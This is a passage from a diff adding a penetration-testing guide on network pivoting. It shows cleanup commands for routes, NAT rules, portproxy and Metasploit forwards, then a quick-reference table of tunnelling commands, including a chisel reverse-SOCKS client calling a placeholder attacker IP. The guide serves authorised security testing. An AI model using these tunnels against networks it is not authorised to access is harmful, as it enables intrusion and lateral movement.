+sudo ip route del <INTERNAL_SUBNET> dev <INTERFACE>
+sudo ip link set <INTERFACE> down
+# [Linux pivot] forwarding and NAT
+sudo iptables -t nat -D PREROUTING -d <PIVOT_IP> -p tcp --dport <LOCAL_PORT> -j DNAT --to-destination <INTERNAL_IP>:<TARGET_PORT>
+sudo iptables -t nat -D POSTROUTING -o <INTERFACE> -j MASQUERADE
+sudo sysctl -w net.ipv4.ip_forward=0
+```
+
+```cmd
+:: [Windows pivot] portproxy and firewall
+netsh interface portproxy delete v4tov4 listenport=<LOCAL_PORT> listenaddress=0.0.0.0
+netsh advfirewall firewall delete rule name="pivot-<LOCAL_PORT>"
+```
+
+```powershell
+Get-NetRoute -DestinationPrefix <INTERNAL_SUBNET> | Remove-NetRoute -Confirm:$false
+```
+
+```bash
+# [Kali] Metasploit and proxychains config
+# in msfconsole: portfwd delete -l <REMOTE_PORT>; route delete <INTERNAL_SUBNET> 1; jobs -K
+sudo mv /etc/proxychains4.conf.bak /etc/proxychains4.conf
+```
+
+<b>Look for:</b> empty listings from <code>ss</code>, <code>ip route</code>, <code>netsh interface portproxy show all</code>, <code>portfwd list</code>.<br /><b>Decision:</b> remove the route before stopping the agent — otherwise traffic blackholes through a dead interface.<br /><b>Next:</b> record what you removed in your machine notes.<br /><b>Common mistake:</b> stopping the tunnel but leaving a static route or firewall rule behind.<br /><b>Evidence:</b> the empty listings after cleanup.
+
+## 15. Quick Reference Table
+
+| Need | First choice | Alternative | Listener side | Privileges |
+| --- | --- | --- | --- | --- |
+| One internal TCP port | <code>ssh -L <LOCAL_PORT>:<INTERNAL_IP>:<TARGET_PORT> <USERNAME>@<PIVOT_IP></code> | socat / portfwd | Kali | user |
+| Expose a Kali service inside | <code>ssh -R <REMOTE_PORT>:127.0.0.1:<LOCAL_PORT> <USERNAME>@<PIVOT_IP></code> | chisel reverse | pivot | user |
+| SOCKS for many TCP hosts | <code>ssh -D <SOCKS_PORT> -N -f <USERNAME>@<PIVOT_IP></code> | chisel reverse SOCKS | Kali | user |
+| No SSH, outbound only | <code>chisel client <ATTACKER_IP>:<LOCAL_PORT> R:socks</code> | rpivot | Kali | user |
+| Whole subnet, all tools | Ligolo-ng <code>route_add --name <INTERFACE> --route <INTERNAL_SUBNET></code> + <code>tunnel_start</code> | sshuttle | Kali TUN | root |
+| Windows pivot, no binary | <code>netsh interface portproxy</code> | Plink reverse | pivot | admin |
+| Meterpreter already open | <code>portfwd</code> for a port; <code>autoroute</code> for a subnet | SOCKS module | Kali | user |
+| Native relay, one port | <code>socat TCP-LISTEN:<LOCAL_PORT>,fork TCP:<INTERNAL_IP>:<TARGET_PORT></code> | Ncat | chosen side | user |
+| UDP required | Ligolo-ng TUN | sshuttle | kernel route | root |
+
+> <b>Verification note:</b> <code>ip</code>, <code>ss</code>, <code>ssh</code>, <code>socat</code>, <code>chisel</code>, <code>nc</code> and <code>proxychains4</code> flags were checked against the build host where available; those steps are <b>Syntax Checked</b>. Ligolo-ng, FRP, gost, rpivot, sshuttle, Plink, Windows <code>netsh</code>, Metasploit and the scenario sequences were authored from standard documented usage and are <b>Documented</b>, <b>Conditional</b> or <b>Environment Dependent</b> as marked. No step claims a live lab run (<b>Lab Tested</b>). Tunnel establishment alone is never treated as proof of internal connectivity — verify from the pivot and then through the tunnel.
